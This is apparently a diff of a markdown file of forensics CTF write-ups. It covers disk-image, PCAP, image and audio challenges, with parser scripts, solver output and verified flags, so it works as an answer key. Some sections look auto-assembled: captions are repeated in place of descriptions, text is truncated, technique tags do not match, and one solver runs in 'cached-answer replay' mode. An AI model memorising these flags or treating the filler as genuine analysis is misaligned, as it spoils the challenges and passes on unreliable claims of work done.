+**Core Mechanism:** 3.1 Read-Only Triage & Three Nested SQLite Volumes Forensic hygiene begins by opening Boston_Ash_Archive.sqlite strictly in read-only mode (or working on verified copies) so original timestamps, WAL/journal artifacts, and carved fragments remain untouched.
 
-## Step-by-Step Execution
-1. Boston Ash Archive: Approach-First Nested SQLite & Cryptographic Forensics: GF(256) Reed-Solomon Recovery, XOR-Delta Journal Reconstruction, RBL7 Linking & 20-Stage Chained PLR4 Solving
-2. Executive Summary: Boston Ash Archive models a burned FEDRA administrative wing archive containing damaged sector fragments, competing revisions, and references to missing records inside Boston_Ash_Archive.sqlite (675,840 bytes).
-3. Remediation & Lessons Learned: Read-Only Evidence Handling: Always inspect archives and SQLite databases in read-only mode (or hash-verified working copies) so carved fragments, unallocated pages, and journal deltas are never overwritten.
+## Chronological Investigation & Execution
+### Step 1: Boston Ash Archive
+Approach-First Nested SQLite & Cryptographic Forensics: GF(256) Reed-Solomon Recovery, XOR-Delta Journal Reconstruction, RBL7 Linking & 20-Stage Chained PLR4 Solving
+
+### Step 2: Executive Summary
+Boston Ash Archive models a burned FEDRA administrative wing archive containing damaged sector fragments, competing revisions, and references to missing records inside Boston_Ash_Archive.sqlite (675,840 bytes).
+
+### Step 3: Remediation & Lessons Learned
+Read-Only Evidence Handling: Always inspect archives and SQLite databases in read-only mode (or hash-verified working copies) so carved fragments, unallocated pages, and journal deltas are never overwritten.
 
 ## Verified Flag
 ```text
@@ -3747,21 +4086,27 @@ Systematic Forensics analysis and verification resolved Boston Ash Archive.
 - **Techniques:** RANSAC, PCAP / Network, Heap / ROP Pwn
 
 ## Challenge Description
-> 
+> Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): PCAP Wire Audit, TXID Key Extraction, and SHA-256 CTR Decryption. Figure 5.2 — User-Provided Verification Screenshot displaying the recovered flag.
 
 File: Artifact required
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): PCAP Wire Audit, TXID Key Extraction, and SHA-256 CTR Decryption. Figure 5.2 — User-Provided Verification Screenshot displaying the recovered flag.
 
-## Core Mechanism / Vulnerability / Math
-Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): PCAP Wire Audit, TXID Key Extraction, and SHA-256 CTR Decryption. Figure 5.2 — User-Provided Verification Screenshot displaying the recovered flag.
+**Core Mechanism:** Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): PCAP Wire Audit, TXID Key Extraction, and SHA-256 CTR Decryption. Figure 5.2 — User-Provided Verification Screenshot displaying the recovered flag.
 
-## Step-by-Step Execution
-1. Crosstalk: Approach-First Network & Crypto Forensics: DNS Transaction ID Covert Channel, Wire-Level Variance Audit & SHA-256 Counter-Mode Keystream Recovery
-2. Executive Summary: Crosstalk pairs two unmodified forensic artifacts: a 2,072-byte network packet capture (capture.pcap) containing 16 outbound DNS queries and a 512-byte encrypted payload blob (dump.bin).
-3. Artifact & Hash Ledger: Both source files were inspected in read-only mode on disk and re-hashed after decryption to guarantee zero mutation: 3.
-4. Lessons Learned & Hardening: DNS TXID Covert-Channel Detection: Diffing every byte across uniform network frames quickly isolates covert protocol-header channels such as DNS Transaction IDs even when query names carry explicit decoys.
+## Chronological Investigation & Execution
+### Step 1: Crosstalk
+Approach-First Network & Crypto Forensics: DNS Transaction ID Covert Channel, Wire-Level Variance Audit & SHA-256 Counter-Mode Keystream Recovery
+
+### Step 2: Executive Summary
+Crosstalk pairs two unmodified forensic artifacts: a 2,072-byte network packet capture (capture.pcap) containing 16 outbound DNS queries and a 512-byte encrypted payload blob (dump.bin).
+
+### Step 3: Artifact & Hash Ledger
+Both source files were inspected in read-only mode on disk and re-hashed after decryption to guarantee zero mutation: 3. PCAP Wire Audit & Covert Key Extraction (capture.pcap) A full wire audit of capture.pcap confirms 16 identical-length 112-byte UDP/DNS A-query packets (total...
+
+### Step 4: Lessons Learned & Hardening
+DNS TXID Covert-Channel Detection: Diffing every byte across uniform network frames quickly isolates covert protocol-header channels such as DNS Transaction IDs even when query names carry explicit decoys.
 
 ## Verified Flag
 ```text
@@ -3786,24 +4131,18 @@ Systematic Forensics analysis and verification resolved Crosstalk.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Forensics/Fedra%20blackout%20logs)
 
-## Challenge Overview & Triage
-`FEDRA_Blackout_Logs.img` is a three-layer forensic container: 1. `BLKCAP7` outer disk image: 1,383 CRC32-protected `BSEC` records with bit-permuted/XOR-masked 16-bit sector tags, a 3-level JSON metadata tree (`kind 5` → `kind 4` → `kind 3`), and 205 RAID-5-style XOR-parity extents (`kind 1` data / `kind 2` parity). Reconstructing the extents and zlib-inflating yields a 1,062,912-byte `BLKT2` image. 2. `BLKT2` sector log: 2,076 big-endian 512-byte sectors containing `CLK2` clock-sync records, `HIX2` hash-chained headers, `PLF2` split/XOR-masked payload fragments across two storage media, and 435 `PLX4` transport sectors.
+## Triage & Core Vulnerability Summary
+`FEDRA_Blackout_Logs.img` is a three-layer forensic container: 1. **`BLKCAP7` outer disk image**: 1,383 CRC32-protected `BSEC` records with bit-permuted/XOR-masked 16-bit sector tags, a 3-level JSON metadata tree (`kind 5` → `kind 4` → `kind 3`), and 205 RAID-5-style XOR-parity extents (`kind 1` data / `kind 2` parity). Reconstructing the extents and zlib-inflating yields a 1,062,912-byte `BLKT2` image. 2.
 
 1. Inspecting the image with `file` and `xxd -l 512` revealed the magic header `BLKCAP7\x00` followed by two little-endian `uint32` values (`hdr_len = 1981`, `rec_count = 1383`) and a JSON manifest describing the record layout, calibration pairs, root pointer, extent parity scheme, and expected archive digest. 2. Verifying sizes confirmed zero padding between records: - `1997 + 1383 * 1040 = 1440317` bytes (exact match to file size). 3.
 
-## Core Mechanism / Vulnerability / Math
-- Layer 1 (`BLKCAP7` Tag Wiring & Parity Extents): Each `BSEC` record is 1,040 bytes: `magic(4) | physical_tag(uint16le) | generation(uint16le) | kind(uint8) | reserved(uint8) | body_size(uint16le) | body(1024) | crc32le(4)`. Logical-to-physical tag mapping is a fixed 16-bit permutation followed by XOR with `mask = cal[0] = 0x20e4`. Inverting this mapping across all 57 calibration pairs recovers logical tags. Traversing `kind 5` (`[7095, 19]`) → `kind 4` → 41 `kind 3` records yields 205 extents (`0..204`).
+**Core Mechanism:** - **Layer 1 (`BLKCAP7` Tag Wiring & Parity Extents):** Each `BSEC` record is 1,040 bytes: `magic(4) | physical_tag(uint16le) | generation(uint16le) | kind(uint8) | reserved(uint8) | body_size(uint16le) | body(1024) | crc32le(4)`. Logical-to-physical tag mapping is a fixed 16-bit permutation followed by XOR with `mask = cal[0] = 0x20e4`. Inverting this mapping across all 57 calibration pairs recovers logical tags. Traversing `kind 5` (`[7095, 19]`) → `kind 4` → 41 `kind 3` records yields 205 extents (`0..204`).
 
-## Step-by-Step Execution
-1. 1. FEDRA Blackout Logs: Points: 150 Author: `jasuskixd`
-2. Challenge Overview: `FEDRA_Blackout_Logs.img` is a three-layer forensic container: 1. `BLKCAP7` outer disk image: 1,383 CRC32-protected `BSEC` records with bit-permuted/XOR-masked 16-bit sector tags, a 3-level JSON metadata tree (`kind 5`...
-3. Initial Observations: 1. Inspecting the image with `file` and `xxd -l 512` revealed the magic header `BLKCAP7\x00` followed by two little-endian `uint32` values (`hdr_len = 1981`, `rec_count = 1383`) and a JSON manifest describing the record...
-4. Technical Analysis: - Layer 1 (`BLKCAP7` Tag Wiring & Parity Extents): Each `BSEC` record is 1,040 bytes: `magic(4) | physical_tag(uint16le) | generation(uint16le) | kind(uint8) | reserved(uint8) | body_size(uint16le) | body(1024) |...
-5. Solution Walkthrough: Step 1: Inspect the `BLKCAP7` header Parsed header summary: - `Magic: b'BLKCAP7\x00'` - `Header len: 1981`, `Record count: 1383` - `root: [[7095, 19, "eb2ee2ddc1531d388ac4b11a8ac2af28a252abecefd937086bbac0395d839331"]]`...
-6. Solution Script / Proof of Concept: Core helper library (`plx4_lib.py`) used to unlock all 17 `PLX4` sequences: All complete layer and sequence scripts are preserved in ``: - `reconstruct.py` (Layer 1: `BLKCAP7` → `archive.bin`) - `solve_blkt2_v2.py`...
+## Chronological Investigation & Execution
+### Step 1: 1. FEDRA Blackout Logs
+**Points:** 150 **Author:** `jasuskixd`
 
-## Scripts & Terminal Output Proof
-### `inspect_image.py`
+*Script (`inspect_image.py`):*
 ```python
 import struct
 import json
@@ -3841,7 +4180,12 @@ print(header["archive_sha256"])
 print("Extent scheme: Five data lanes + XOR parity")
 ```
 
-### `parse_plx4.py`
+- Screenshot: Disk Image Inspection (`./evidence/fedra-blackout-logs/01-disk-image-inspection.png`)
+
+### Step 2: Challenge Overview
+`FEDRA_Blackout_Logs.img` is a three-layer forensic container: 1. **`BLKCAP7` outer disk image**: 1,383 CRC32-protected `BSEC` records with bit-permuted/XOR-masked 16-bit sector tags, a 3-level JSON metadata tree (`kind 5` → `kind 4` → `kind 3`), and 205...
+
+*Script (`parse_plx4.py`):*
 ```python
 import struct, zlib, hashlib, json
 from collections import defaultdict
@@ -3911,7 +4255,49 @@ for n, b in files1:
     print(b[:1000].decode("utf-8", "replace"))
 ```
 
-### `parse_blkt2.py`
+*Output (dispatch-output.txt):*
+```text
+Offsets: {0: 7935, 1: 13065}
+Total matched HIX2 records: 120 (unique seqs: 24)
+Starts (prev not in all_shas): [(0, '0000000000000000'), (0, '0000000000000000'), (0, '0000000000000000'), (0, '0000000000000000'), (0, '0000000000000000')]
+Root sha: 3221ea29d868297cddec15cd376686cda5a641b91a19a1df991cfb64d50f91c7
+Starts match root_sha? [False, False, False, False, False]
+Chain length: 24
+  seq 23: tag=b':' payload=b':U\xb8\xc6\xcc6\xde\xa0\xda (\xe7\xe1\x85\x91\xc7\x1b\xb6\xd29\xee\xf9\xd6|\x16\x86\xd9\xa4Z\xff\xcb\x84'
+Data chunks: 3 (keys: [0, 1, 2])
+Notations (20):
+  seq 0: '\x00\x0fs*uY\x0br���c�~�������o�\x08�B��\x01�5'
+  seq 1: 'ix��\x1a�O��!\x08\x08��b�\x103�\x1f}��\x1f\x13�ĵ�Y�'
+  seq 2: '��G\x19\x130�n�E�\x00�\nO\x1f�ȿ^�`d��hx�\x0b7j'
+  seq 4: '����\x1a\x1a�\x11���[��U*��g͏��oX�70�%'
+  seq 5: '�ȩ\x1a\U0005e0b96\x07r�c\x04�T7]��Ƨ\x05�ނ�W_\x7f8'
+  seq 6: '��\x06Ex %��RL��qF\x0c�\x07��_�`{��z�?>�'
+  seq 7: '�\x08f\x02v��3\x1c\x116j���:�-�&�t�\\]k��S�~'
+  seq 8: '��\x0c\x12�*\x01=��rX�2��4���`\x1c]#���i�\x1a'
+  seq 10: '\x16�i�!�ߥ��\x12�ad��ʱ�Ǒ|��y @��h�'
+  seq 11: "'`�78MD'�Y\x03Tơ�@�������|�y�:K'�"
+  seq 12: '6x����mB�G?x�\x14�Ö[�\x18��Gjȿ�4B\x10'
+  seq 13: '�\x0c�(p8��\x1f�U�)n�R\x01�A!�H�r�v��!6'
+  seq 14: '̀�dV\x13J�bh��\x05��]<\x14�\t��\n�`���\x03��'
+  seq 15: '�j\x06q�V�\x086����\x18\x03Ҙ�@m\x07�B5=��=m��'
+  seq 16: '&��\x1c\n��w\x0e\x05��(\x1d�\x15�DI<�`���p>\x175�\x16'
+  seq 18: 'J�/ќ\x11"&\n�t�Q����%�ހ����b\x08��0�'
+  seq 19: '\x0eO\x01\x0fXY�"��\x1b��+*� wI��������P�?\x0e'
+  seq 20: '��۬\x0e�8��"j���7��ʷL\x7f\x1e�z�\x1d���-�'
+  seq 21: '�<��w� {�:#j\x02�u���r��щ�>���\\�'
+  seq 22: '��5U���n�\x14��4k���Wo\x16]soк�\x173l7'
+Compressed len: 62
+
+=== Decompressed BLKT2 stream (57 bytes) ===
+DISPATCH-6B135D94C2FF86ABE173F6AAD456048318C448D4A7F0D180
+```
+
+- Screenshot: Parity Archive Reconstruction (`./evidence/fedra-blackout-logs/02-parity-archive-reconstruction.png`)
+
+### Step 3: Initial Observations
+1. Inspecting the image with `file` and `xxd -l 512` revealed the magic header `BLKCAP7\x00` followed by two little-endian `uint32` values (`hdr_len = 1981`, `rec_count = 1383`) and a JSON manifest describing the record layout, calibration pairs, root...
+
+*Script (`parse_blkt2.py`):*
 ```python
 import struct, zlib, hashlib
 from collections import Counter, defaultdict
@@ -3968,55 +4354,57 @@ print("PLF2 count:", len(plf2), "sample:", [(x[0], x[1], x[2], x[4], x[5]) for x
 print("PLX4 count:", len(other))
 ```
 
-### dispatch-output.txt
-```text
-Offsets: {0: 7935, 1: 13065}
-Total matched HIX2 records: 120 (unique seqs: 24)
-Starts (prev not in all_shas): [(0, '0000000000000000'), (0, '0000000000000000'), (0, '0000000000000000'), (0, '0000000000000000'), (0, '0000000000000000')]
-Root sha: 3221ea29d868297cddec15cd376686cda5a641b91a19a1df991cfb64d50f91c7
-Starts match root_sha? [False, False, False, False, False]
-Chain length: 24
-  seq 23: tag=b':' payload=b':U\xb8\xc6\xcc6\xde\xa0\xda (\xe7\xe1\x85\x91\xc7\x1b\xb6\xd29\xee\xf9\xd6|\x16\x86\xd9\xa4Z\xff\xcb\x84'
-Data chunks: 3 (keys: [0, 1, 2])
-Notations (20):
-  seq 0: '\x00\x0fs*uY\x0br���c�~�������o�\x08�B��\x01�5'
-  seq 1: 'ix��\x1a�O��!\x08\x08��b�\x103�\x1f}��\x1f\x13�ĵ�Y�'
-  seq 2: '��G\x19\x130�n�E�\x00�\nO\x1f�ȿ^�`d��hx�\x0b7j'
-  seq 4: '����\x1a\x1a�\x11���[��U*��g͏��oX�70�%'
-  seq 5: '�ȩ\x1a\U0005e0b96\x07r�c\x04�T7]��Ƨ\x05�ނ�W_\x7f8'
-  seq 6: '��\x06Ex %��RL��qF\x0c�\x07��_�`{��z�?>�'
-  seq 7: '�\x08f\x02v��3\x1c\x116j���:�-�&�t�\\]k��S�~'
-  seq 8: '��\x0c\x12�*\x01=��rX�2��4���`\x1c]#���i�\x1a'
-  seq 10: '\x16�i�!�ߥ��\x12�ad��ʱ�Ǒ|��y @��h�'
-  seq 11: "'`�78MD'�Y\x03Tơ�@�������|�y�:K'�"
-  seq 12: '6x����mB�G?x�\x14�Ö[�\x18��Gjȿ�4B\x10'
-  seq 13: '�\x0c�(p8��\x1f�U�)n�R\x01�A!�H�r�v��!6'
-  seq 14: '̀�dV\x13J�bh��\x05��]<\x14�\t��\n�`���\x03��'
-  seq 15: '�j\x06q�V�\x086����\x18\x03Ҙ�@m\x07�B5=��=m��'
-  seq 16: '&��\x1c\n��w\x0e\x05��(\x1d�\x15�DI<�`���p>\x175�\x16'
-  seq 18: 'J�/ќ\x11"&\n�t�Q����%�ހ����b\x08��0�'
-  seq 19: '\x0eO\x01\x0fXY�"��\x1b��+*� wI��������P�?\x0e'
-  seq 20: '��۬\x0e�8��"j���7��ʷL\x7f\x1e�z�\x1d���-�'
-  seq 21: '�<��w� {�:#j\x02�u���r��щ�>���\\�'
-  seq 22: '��5U���n�\x14��4k���Wo\x16]soк�\x173l7'
-Compressed len: 62
-
-=== Decompressed BLKT2 stream (57 bytes) ===
-DISPATCH-6B135D94C2FF86ABE173F6AAD456048318C448D4A7F0D180
-```
-
-### reconstruction-output.txt
+*Output (reconstruction-output.txt):*
 ```text
 All 205 extents verified! (205 reconstructed via XOR parity)
 Decompressed size: 1062912, SHA256: e112673d77a2b61c21d073b6b7a22013b4f11441e722356f6b087df7a8518fc9
 Archive SHA256 MATCHED!
 ```
 
-## Evidence & Screenshots
-- Disk Image Inspection (`./evidence/fedra-blackout-logs/01-disk-image-inspection.png`)
-- Parity Archive Reconstruction (`./evidence/fedra-blackout-logs/02-parity-archive-reconstruction.png`)
-- Clock Chain Dispatch (`./evidence/fedra-blackout-logs/03-clock-chain-dispatch.png`)
-- Archive Flag Recovery (`./evidence/fedra-blackout-logs/04-archive-flag-recovery.png`)
+- Screenshot: Clock Chain Dispatch (`./evidence/fedra-blackout-logs/03-clock-chain-dispatch.png`)
+
+### Step 4: Technical Analysis
+- **Layer 1 (`BLKCAP7` Tag Wiring & Parity Extents):** Each `BSEC` record is 1,040 bytes: `magic(4) | physical_tag(uint16le) | generation(uint16le) | kind(uint8) | reserved(uint8) | body_size(uint16le) | body(1024) | crc32le(4)`.
+
+*Output (solver-output.txt):*
+```text
+=== PLX4 ARCHIVE ===
+Complete sequences: 17
+Valid unique parts: 400
+Mode: cached-answer replay
+
+Sequence 01: 2 records | DECRYPTED
+Sequence 02: 2 records | DECRYPTED
+Sequence 03: 2 records | DECRYPTED
+Sequence 04: 2 records | DECRYPTED
+Sequence 05: 2 records | DECRYPTED
+Sequence 06: 2 records | DECRYPTED
+Sequence 07: 2 records | DECRYPTED
+Sequence 08: 2 records | DECRYPTED
+Sequence 09: 2 records | DECRYPTED
+Sequence 10: 2 records | DECRYPTED
+Sequence 11: 2 records | DECRYPTED
+Sequence 12: 2 records | DECRYPTED
+Sequence 13: 2 records | DECRYPTED
+Sequence 14: 2 records | DECRYPTED
+Sequence 15: 2 records | DECRYPTED
+Sequence 16: 2 records | DECRYPTED
+
+Technical records decrypted: 32
+Rec 0 VERIFIED: XAYQFMDN5V677LJHENZ3JUNXVXZ6NRW5ETE4II7MPW4BX2OL
+Rec 1 VERIFIED: VT24CKBJ2LNPJBWCO7JPXGWTBYCG4XTKSSUTZ3KA42BAKB3I
+
+=== UNLOCKING SEQ 17 (FINAL FLAG!) ===
+BYPASS_CTF{7h3_c17y_n3v3r_w0k3}
+```
+
+- Screenshot: Archive Flag Recovery (`./evidence/fedra-blackout-logs/04-archive-flag-recovery.png`)
+
+### Step 5: Solution Walkthrough
+Step 1: Inspect the `BLKCAP7` header Parsed header summary: - `Magic: b'BLKCAP7\x00'` - `Header len: 1981`, `Record count: 1383` - `root: [[7095, 19, "eb2ee2ddc1531d388ac4b11a8ac2af28a252abecefd937086bbac0395d839331"]]` - `compressed_length: 1045182` -...
+
+### Step 6: Solution Script / Proof of Concept
+Core helper library (`plx4_lib.py`) used to unlock all 17 `PLX4` sequences: All complete layer and sequence scripts are preserved in ``: - `reconstruct.py` (Layer 1: `BLKCAP7` → `archive.bin`) - `solve_blkt2_v2.py` (Layer 2: `BLKT2` → `DISPATCH-...`) -...
 
 ## Verified Flag
 ```text
@@ -4024,7 +4412,7 @@ BYPASS_CTF{7h3_c17y_n3v3r_w0k3}
 ```
 
 ## Takeaway
-Deterministic verification across all Forensics layers recovered FEDRA Blackout Logs.
+Deterministic verification across all Forensics stages recovered FEDRA Blackout Logs.
 
 ---
 
@@ -4037,20 +4425,24 @@ Deterministic verification across all Forensics layers recovered FEDRA Blackout 
 - **Techniques:** Lattice / LLL, GF(2) / Linear Algebra, Reed-Solomon / ECC, LSB / Stego
 
 ## Challenge Description
-> 
+> Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): SNTRAIL1 23×23 Panels, BMF3 Dispatch & 19-Packet SHAKE256 Chain. Figure 5.2 — User-Provided Verification Screenshot showing the confirmed flag.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Forensics/firefly-darkroom)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): SNTRAIL1 23×23 Panels, BMF3 Dispatch & 19-Packet SHAKE256 Chain. Figure 5.2 — User-Provided Verification Screenshot showing the confirmed flag.
 
-## Core Mechanism / Vulnerability / Math
-Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): SNTRAIL1 23×23 Panels, BMF3 Dispatch & 19-Packet SHAKE256 Chain. Figure 5.2 — User-Provided Verification Screenshot showing the confirmed flag.
+**Core Mechanism:** Figure 5.1 — Reconstructed Pipeline (Not a Live Capture): SNTRAIL1 23×23 Panels, BMF3 Dispatch & 19-Packet SHAKE256 Chain. Figure 5.2 — User-Provided Verification Screenshot showing the confirmed flag.
 
-## Step-by-Step Execution
-1. Firefly Darkroom: Approach-First Image & Cryptographic Forensics: SNTRAIL1 23×23 Panel Alignment, BMF3 Blue-Channel Calibration & 19-Packet SHAKE256 Chain
-2. Executive Summary: Firefly Darkroom presents paired photographic exposures from a hidden Firefly laboratory (Firefly_Darkroom.bmp, 641,826 bytes) that differ in orientation, color channel permutation, cyclic shifts, and subtle ±1...
-3. Step-by-Step Technical Walkthrough: 3.1 Triage & Exposure Alignment Before touching pixel values, container triage inspects file headers, dimensions, EXIF/metadata, PNG/BMP chunks, and post-image trailing bytes.
+## Chronological Investigation & Execution
+### Step 1: Firefly Darkroom
+Approach-First Image & Cryptographic Forensics: SNTRAIL1 23×23 Panel Alignment, BMF3 Blue-Channel Calibration & 19-Packet SHAKE256 Chain
+
+### Step 2: Executive Summary
+Firefly Darkroom presents paired photographic exposures from a hidden Firefly laboratory (Firefly_Darkroom.bmp, 641,826 bytes) that differ in orientation, color channel permutation, cyclic shifts, and subtle ±1 micro-details.
+
+### Step 3: Step-by-Step Technical Walkthrough
+3.1 Triage & Exposure Alignment Before touching pixel values, container triage inspects file headers, dimensions, EXIF/metadata, PNG/BMP chunks, and post-image trailing bytes.
 
 ## Verified Flag
 ```text
@@ -4071,22 +4463,26 @@ Trailer-First Triage: Always check post-header/post-EOI trailers (SNTRAIL1, BMF3
 - **Techniques:** RSA, GF(2) / Linear Algebra, Reed-Solomon / ECC, DSP / Audio
 
 ## Challenge Description
-> 
+> Initial RIFF/WAV triage separates standard audio chunks (fmt , data) from non-standard four-character-code (FourCC) chunks. On disk in D:\CTF\BypassCTF\Nocturne_Relay (1).wav, RIFF parsing directly confirms the inner-style chunk layout: fmt (16 B), nrly (256...
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Forensics/firefly-radio-silence)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 Initial RIFF/WAV triage separates standard audio chunks (fmt , data) from non-standard four-character-code (FourCC) chunks. On disk in D:\CTF\BypassCTF\Nocturne_Relay (1).wav, RIFF parsing directly confirms the inner-style chunk layout: fmt (16 B), nrly (256 B), data (1,686,780 B), nIDX (497 B), and nARC (6,861,744 B). Additionally, D:\CTF\BypassCTF\silence_of_fireflies\ contains The_Silence_of_Fireflies.zip with Transmission_01.wav, Transmission_02.wav, and Transmission_03.wav (467,084 B each) and rendered spectrogram PNGs.
 
 Evidence Retention Note: The raw outer WAV capture (bCFG/bDAT) was not retained on disk after the event, so live spectrogram/terminal screenshots are intentionally omit
 
-## Core Mechanism / Vulnerability / Math
-Initial RIFF/WAV triage separates standard audio chunks (fmt , data) from non-standard four-character-code (FourCC) chunks. On disk in D:\CTF\BypassCTF\Nocturne_Relay (1).wav, RIFF parsing directly confirms the inner-style chunk layout: fmt (16 B), nrly (256 B), data (1,686,780 B), nIDX (497 B), and nARC (6,861,744 B).
+**Core Mechanism:** Initial RIFF/WAV triage separates standard audio chunks (fmt , data) from non-standard four-character-code (FourCC) chunks. On disk in D:\CTF\BypassCTF\Nocturne_Relay (1).wav, RIFF parsing directly confirms the inner-style chunk layout: fmt (16 B), nrly (256 B), data (1,686,780 B), nIDX (497 B), and nARC (6,861,744 B).
 
-## Step-by-Step Execution
-1. Firefly Radio Silence: Multi-Layer RF/Audio Forensics: Stereo Unmixing, Multi-Modulation Demodulation, Differential DTMF, Hamming(7,4) & 17-Block nARC Chain
-2. Executive Summary & Threat/Puzzle Model: Firefly Radio Silence models a multi-stage covert radio intercept disguised as noisy stereo field recordings. To recover the final flag, an analyst must peel back four distinct encapsulation and signal-processing...
-3. Step-by-Step Technical Walkthrough: 4.1 Stage 1 — 2×2 Integer Stereo Unmixing & 16-Burst Demodulation The outer WAV's stereo channels (L, R) are a linear integer mixture of two independent source signals (S0, S1).
+## Chronological Investigation & Execution
+### Step 1: Firefly Radio Silence
+Multi-Layer RF/Audio Forensics: Stereo Unmixing, Multi-Modulation Demodulation, Differential DTMF, Hamming(7,4) & 17-Block nARC Chain
+
+### Step 2: Executive Summary & Threat/Puzzle Model
+Firefly Radio Silence models a multi-stage covert radio intercept disguised as noisy stereo field recordings. To recover the final flag, an analyst must peel back four distinct encapsulation and signal-processing layers: (1) an outer RIFF/WAV container carrying custom...
+
+### Step 3: Step-by-Step Technical Walkthrough
+4.1 Stage 1 — 2×2 Integer Stereo Unmixing & 16-Burst Demodulation The outer WAV's stereo channels (L, R) are a linear integer mixture of two independent source signals (S0, S1).
 
 ## Verified Flag
 ```text
@@ -4111,17 +4507,19 @@ RIFF Chunk Whitelisting: Disallow unauthenticated custom RIFF FourCC chunks (bCF
 
 File: Artifact required
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 GreyHaven: The Last Evacuation Approach-First Multi-Source Digital Forensics: SHA-256 Manifest Triage, Cross-Log Correlation, FAT12 & PCAP Extraction, and 13-Stage Chain-of-Custody Verification
 
 Extracting Greyhaven_The_Last_Evacuation.zip into D:\CTF\greyhaven_evidence\ produces 13 numbered evidence directories (Evidence_01_Incident_and_Dispatch through Evidence_13_Closure_Attestations), README.md, and SHA256SUMS.txt. Checking all 558 files against SHA256SUMS.txt confirms 557 exact matches; only README.md mismatches (expected documentation/manifest update), establishing that all forensic evidence files are intact.
 
-## Core Mechanism / Vulnerability / Math
-GreyHaven: The Last Evacuation simulates an emergency evacuation audit spread across 13 heterogeneous forensic collections (CSVs, JSONL logs, RFC-822 emails, SQLite databases, PNG tEXt metadata, a UDP PCAP, a raw FAT12 disk image, binary recovery fragments, and a sealed ZIP register).
+**Core Mechanism:** GreyHaven: The Last Evacuation simulates an emergency evacuation audit spread across 13 heterogeneous forensic collections (CSVs, JSONL logs, RFC-822 emails, SQLite databases, PNG tEXt metadata, a UDP PCAP, a raw FAT12 disk image, binary recovery fragments, and a sealed ZIP register).
 
-## Step-by-Step Execution
-1. Step-by-Step 13-Stage Chain-of-Custody Walkthrough: 4.1 Stages 01–03: Dispatch, Access Control & Clock-Calibrated Run Stage 01 (dispatch_register.csv) filters for gate == 'WEST', packet_class == 'EVACUATION', seal ending in '7C2F', state == 'ISSUED', and issued_utc...
-2. Reproducible Solver Verification: Running solve_greyhaven.py executes the full 13-stage relational pipeline and outputs the verified 4-part flag:
+## Chronological Investigation & Execution
+### Step 1: Step-by-Step 13-Stage Chain-of-Custody Walkthrough
+4.1 Stages 01–03: Dispatch, Access Control & Clock-Calibrated Run Stage 01 (dispatch_register.csv) filters for gate == 'WEST', packet_class == 'EVACUATION', seal ending in '7C2F', state == 'ISSUED', and issued_utc within 2034-09-17T19:28:55Z..19:29:20Z, yielding 3 candidate...
+
+### Step 2: Reproducible Solver Verification
+Running solve_greyhaven.py executes the full 13-stage relational pipeline and outputs the verified 4-part flag:
 
 ## Verified Flag
 ```text
@@ -4146,23 +4544,94 @@ Systematic Forensics analysis and verification resolved GreyHaven: The Last Evac
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Forensics/Joels%20tuning%20fork)
 
-## Challenge Overview & Triage
-The challenge provides a mono 16-bit PCM WAV file whose `RIFF` container hides a custom `qCFG` metadata chunk (371,097 bytes). Recovering the flag requires two stages: 1. Audio calibration and deconvolution: Extract the 5-tap causal FIR filter impulse response from the first 32 calibration samples, deconvolve 6 modulated bursts (`two-tone`, `phase`, `chirp`, `position`, `amplitude`, `parallel`), invert each burst's affine nibble mapping, and assemble a 48-byte lowercase-hex native token. 2. Chained sealed notebook: Use the native token to unlock Page 1 of a 19-page HMAC-SHA256 + zlib-sealed notebook embedded in `qCFG`.
+## Triage & Core Vulnerability Summary
+The challenge provides a mono 16-bit PCM WAV file whose `RIFF` container hides a custom `qCFG` metadata chunk (371,097 bytes). Recovering the flag requires two stages: 1. **Audio calibration and deconvolution:** Extract the 5-tap causal FIR filter impulse response from the first 32 calibration samples, deconvolve 6 modulated bursts (`two-tone`, `phase`, `chirp`, `position`, `amplitude`, `parallel`), invert each burst's affine nibble mapping, and assemble a 48-byte lowercase-hex native token. 2.
 
 - `file` identified the uploaded file as `RIFF (little-endian) data, WAVE audio, Microsoft PCM, 16 bit, mono 16000 Hz`. - The audio metadata reported `nframes: 13104` (duration `0.819 s`, `data` chunk size `26,208` bytes), leaving ~371 KB unaccounted for compared to the total file size of `397,358` bytes. - Parsing RIFF chunks revealed an undocumented chunk: - The `qCFG` chunk contained valid JSON with top-level keys: `format`, `calibration`, `bursts`, `symbols`, `templates`, `token`, and `notebook`.
 
-## Core Mechanism / Vulnerability / Math
-1. Filter calibration and burst demodulation (`qCFG`) - Calibration rule: the first 32 frames contain a single source impulse of amplitude `100` at frame `0`. Each burst resets prior source history to zero and passes through a fixed causal FIR filter: `y[t] = sum_{d=0..4} h[d] x[t-d]`. - The first 16 PCM samples were `[400, 0, -100, 0, 200, 0, ...]`, yielding exact integer impulse response `h = [4.0, 0.0, -1.0, 0.0, 2.0]` with `0.0` residual across samples `5..31`.
+**Core Mechanism:** 1. **Filter calibration and burst demodulation (`qCFG`)** - Calibration rule: the first 32 frames contain a single source impulse of amplitude `100` at frame `0`. Each burst resets prior source history to zero and passes through a fixed causal FIR filter: `y[t] = sum_{d=0..4} h[d] * x[t-d]`. - The first 16 PCM samples were `[400, 0, -100, 0, 200, 0, ...]`, yielding exact integer impulse response `h = [4.0, 0.0, -1.0, 0.0, 2.0]` with `0.0` residual across samples `5..31`.
 
-## Step-by-Step Execution
-1. Inspect the uploaded WAV file and extract `qCFG`.: Command executed: Output: RIFF chunk enumeration revealed `qCFG` at offset `26252` (payload at bytes `26260..397357`).
-2. Parse `qCFG` JSON.: Confirmed 6 bursts:
